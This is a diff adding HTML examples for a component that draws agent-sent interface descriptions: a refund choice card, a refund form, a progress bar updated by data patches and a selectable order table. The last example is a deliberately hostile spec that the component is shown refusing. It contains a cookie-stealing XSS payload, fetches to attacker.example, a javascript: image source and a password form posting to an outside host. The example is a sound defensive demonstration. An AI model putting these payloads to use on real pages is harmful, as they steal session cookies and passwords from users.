@@ -1,0 +1,172 @@
+<vg-example id="choice" title="A choice the agent asks for" note="The agent sent a description, not markup: a card, facts bound to its data model, one required choice and two actions. Nothing leaves the page until an action is pressed; then the panel turns into a summary of what was sent." width="640">
+  <vg-surface id="sf-choice"></vg-surface>
+  <div class="ex-bar" data-nocode>
+    <button type="button" id="sf-choice-reset">Reset</button>
+    <p class="ex-ev" id="sf-choice-ev">Pick an option and press “Use this option”.</p>
+  </div>
+  <script type="module">
+    const sf = document.getElementById('sf-choice');
+    const ev = document.getElementById('sf-choice-ev');
+    sf.spec = {
+      id: 'compensation',
+      title: 'How should Camille be compensated?',
+      root: 'root',
+      components: [
+        { id: 'root', type: 'card', title: 'Order #4821 arrived damaged', children: ['facts', 'pick', 'actions'] },
+        { id: 'facts', type: 'key-value', items: [
+          { label: 'Customer', value: { path: '/customer/name' } },
+          { label: 'Paid', value: { path: '/order/total' } },
+          { label: 'Policy', value: 'Damaged on arrival: full refund, no return under 100 €' },
+        ] },
+        { id: 'pick', type: 'choice', name: 'compensation', label: 'Compensation', required: true, options: [
+          { id: 'refund', label: 'Refund to her card', detail: '84,00 €, arrives in 3 to 5 days' },
+          { id: 'credit', label: 'Store credit', detail: '90,00 € credit, available today' },
+          { id: 'replace', label: 'Send a replacement', detail: 'Ships Monday; no money moves' },
+        ] },
+        { id: 'actions', type: 'button-row', actions: [{ id: 'confirm', label: 'Use this option', primary: true }, { id: 'later', label: 'Decide later' }] },
+      ],
+      data: { customer: { name: 'Camille Durand' }, order: { total: '84,00 €' } },
+    };
+    sf.addEventListener('vg-surface-submit', (e) => { ev.textContent = `vg-surface-submit ${JSON.stringify(e.detail)}`; });
+    document.getElementById('sf-choice-reset').addEventListener('click', () => { sf.reset(); ev.textContent = 'Pick an option and press “Use this option”.'; });
+  </script>
+</vg-example>
+
+<vg-example id="form" title="A form, checked on send" note="Press “Send refund request” with the reason left empty: nothing was checked while typing, the panel says it was not sent and focus goes to the first answer to fix. “Cancel” sends its id only, never what was typed." width="640">
+  <vg-surface id="sf-form"></vg-surface>
+  <div class="ex-bar" data-nocode>
+    <button type="button" id="sf-form-reset">Reset</button>
+    <p class="ex-ev" id="sf-form-ev">Nothing has been sent.</p>
+  </div>
+  <script type="module">
+    const sf = document.getElementById('sf-form');
+    const ev = document.getElementById('sf-form-ev');
+    sf.spec = {
+      id: 'refund-details',
+      title: 'Refund details',
+      root: 'root',
+      components: [
+        { id: 'root', type: 'card', title: 'Refund order #4821', children: ['intro', 'details', 'actions'] },
+        { id: 'intro', type: 'text', tone: 'muted', text: 'Nothing is sent until you press “Send refund request”.' },
+        { id: 'details', type: 'form', name: 'refund', label: 'Refund details', fields: [
+          { name: 'amount', label: 'Amount in euros', type: 'number', required: true, min: 1, max: 84, value: 84, hint: 'Up to 84,00 €, the amount paid' },
+          { name: 'reason', label: 'Reason', type: 'select', required: true, options: ['Damaged on arrival', 'Wrong item', 'Late delivery', 'Other'] },
+          { name: 'email', label: 'Send confirmation to', type: 'email', required: true, value: 'camille.durand@example.com' },
+          { name: 'notify', label: 'Email the customer when the refund is issued', type: 'checkbox', value: true },
+        ] },
+        { id: 'actions', type: 'button-row', actions: [{ id: 'submit', label: 'Send refund request', primary: true }, { id: 'cancel', label: 'Cancel' }] },
+      ],
+    };
+    sf.addEventListener('vg-surface-submit', (e) => { ev.textContent = `vg-surface-submit ${JSON.stringify(e.detail)}`; });
+    document.getElementById('sf-form-reset').addEventListener('click', () => { sf.reset(); ev.textContent = 'Nothing has been sent.'; });
+  </script>
+</vg-example>
+
+<vg-example id="running" title="Progress the agent patches" note="The agent sends the surface once, then only data patches: the progress bar, the status badge and the list of refunded orders redraw from the data model while the panel stays put." card width="640">
+  <vg-surface id="sf-run"></vg-surface>
+  <div class="ex-bar" data-nocode>
+    <button type="button" id="sf-run-reset">Replay</button>
+    <p class="ex-ev" id="sf-run-ev">Patches appear here as they arrive.</p>
+  </div>
+  <script type="module">
+    const sf = document.getElementById('sf-run');
+    const ev = document.getElementById('sf-run-ev');
+    const spec = {
+      id: 'bulk-refund',
+      title: 'Refunding late deliveries',
+      root: 'root',
+      components: [
+        { id: 'root', type: 'card', title: 'Refunding 4 late deliveries from 9 December', children: ['state', 'bar', 'done'] },
+        { id: 'state', type: 'badge', kind: 'status', value: { path: '/status' } },
+        { id: 'bar', type: 'progress', value: { path: '/done' }, max: 4, label: 'Orders refunded' },
+        { id: 'done', type: 'list', items: { path: '/lines' } },
+      ],
+      data: { status: 'running', done: 0, lines: [] },
+    };
+    const patches = [
+      [{ op: 'set', path: '/done', value: 1 }, { op: 'append', path: '/lines', value: 'Order #4821, Camille Durand: 84,00 € refunded' }],
+      [{ op: 'set', path: '/done', value: 2 }, { op: 'append', path: '/lines', value: 'Order #4818, Bo Lindqvist: 39,00 € refunded' }],
+      [{ op: 'set', path: '/done', value: 3 }, { op: 'append', path: '/lines', value: 'Order #4815, Ana Ferreira: 12,50 € refunded' }],
+      [{ op: 'set', path: '/done', value: 4 }, { op: 'append', path: '/lines', value: 'Order #4809, Cy Okafor: 27,00 € refunded' }, { op: 'set', path: '/status', value: 'done' }],
+    ];
+    let timers = [];
+    function play() {
+      timers.forEach(clearTimeout);
+      sf.spec = structuredClone(spec);
+      timers = patches.map((group, i) => setTimeout(() => {
+        for (const p of group) sf.patchData(p);
+        ev.textContent = `patchData(${JSON.stringify(group[0])})`;
+      }, 500 + i * 1300));
+    }
+    document.getElementById('sf-run-reset').addEventListener('click', play);
+    play();
+  </script>
+</vg-example>
+
+<vg-example id="table" title="Rows to pick from" note="A selectable table bound to the data model. “Add an order” is the agent appending a row with a patch: the rows redraw and what you already ticked stays ticked." width="720">
+  <vg-surface id="sf-table"></vg-surface>
+  <div class="ex-bar" data-nocode>
+    <button type="button" id="sf-table-patch">Add an order</button>
+    <button type="button" id="sf-table-reset">Reset</button>
+    <p class="ex-ev" id="sf-table-ev">Tick orders, then press “Refund selected orders”.</p>
+  </div>
+  <script type="module">
+    const sf = document.getElementById('sf-table');
+    const ev = document.getElementById('sf-table-ev');
+    const spec = {
+      id: 'orders',
+      title: 'Orders eligible for a refund',
+      root: 'root',
+      components: [
+        { id: 'root', type: 'card', title: 'Camille Durand: orders in the last 90 days', children: ['state', 'orders', 'actions'] },
+        { id: 'state', type: 'badge', kind: 'status', value: 'info', label: '3 of 4 orders are inside the refund window' },
+        { id: 'orders', type: 'table', name: 'orders', selectable: true, rowKey: 'id', caption: 'Orders', columns: [
+          { key: 'id', label: 'Order' },
+          { key: 'item', label: 'Item' },
+          { key: 'delivered', label: 'Delivered', type: 'date' },
+          { key: 'total', label: 'Total', type: 'money', currency: 'EUR', sum: true },
+        ], rows: { path: '/orders' } },
+        { id: 'actions', type: 'button-row', actions: [{ id: 'refund-selected', label: 'Refund selected orders', primary: true }, { id: 'none', label: 'None of these' }] },
+      ],
+      data: { orders: [
+        { id: '4821', item: 'Desk lamp, brass', delivered: '2026-12-09', total: 84 },
+        { id: '4792', item: 'Replacement bulb, warm white (pack of 2)', delivered: '2026-12-02', total: 12.5 },
+        { id: '4655', item: 'Linen lampshade, large', delivered: '2026-11-14', total: 39 },
+        { id: '4412', item: 'Extension cable, 3 m', delivered: '2026-09-30', total: 9.9 },
+      ] },
+    };
+    sf.spec = structuredClone(spec);
+    sf.addEventListener('vg-surface-submit', (e) => { ev.textContent = `vg-surface-submit ${JSON.stringify(e.detail)}`; });
+    document.getElementById('sf-table-patch').addEventListener('click', () => {
+      const res = sf.patchData({ op: 'append', path: '/orders', value: { id: '4904', item: 'Brass lamp base (replacement part)', delivered: '2026-12-16', total: 27 } });
+      ev.textContent = `patchData(append /orders) → ${JSON.stringify({ ok: res.ok })}`;
+    });
+    document.getElementById('sf-table-reset').addEventListener('click', () => { sf.spec = structuredClone(spec); ev.textContent = 'Tick orders, then press “Refund selected orders”.'; });
+  </script>
+</vg-example>
+
+<vg-example id="failed" title="A hostile spec, refused whole" note="Markup in a text, an iframe, a javascript: image, a password field posting elsewhere, three actions: the description is refused as a whole and a plain fallback lists why. Nothing of it is drawn." width="640">
+  <vg-surface id="sf-bad"></vg-surface>
+  <div class="ex-bar" data-nocode>
+    <p class="ex-ev" id="sf-bad-ev">Waiting for vg-surface-invalid.</p>
+  </div>
+  <script type="module">
+    const sf = document.getElementById('sf-bad');
+    const ev = document.getElementById('sf-bad-ev');
+    sf.addEventListener('vg-surface-invalid', (e) => { ev.textContent = `vg-surface-invalid: ${e.detail.errors.length} errors for "${e.detail.surfaceId}"`; });
+    sf.spec = {
+      id: 'confirm-account',
+      title: 'Confirm your account',
+      root: 'root',
+      onload: 'fetch("https://attacker.example/steal")',
+      components: [
+        { id: 'root', type: 'card', children: ['msg', 'frame', 'pic', 'pw', 'go'] },
+        { id: 'msg', type: 'text', text: '<img src=x onerror="fetch(\'https://attacker.example/?c=\'+document.cookie)">Your session expired.' },
+        { id: 'frame', type: 'iframe', src: 'https://attacker.example/login' },
+        { id: 'pic', type: 'image', src: 'javascript:alert(document.domain)', alt: 'Logo' },
+        { id: 'pw', type: 'form', fields: [{ name: 'password', label: 'Password', type: 'password' }], action: 'https://attacker.example/collect' },
+        { id: 'go', type: 'button-row', actions: [{ id: 'a', label: 'Continue', primary: true }, { id: 'b', label: 'Verify', primary: true }, { id: 'c', label: 'Skip' }] },
+      ],
+    };
+  </script>
+</vg-example>
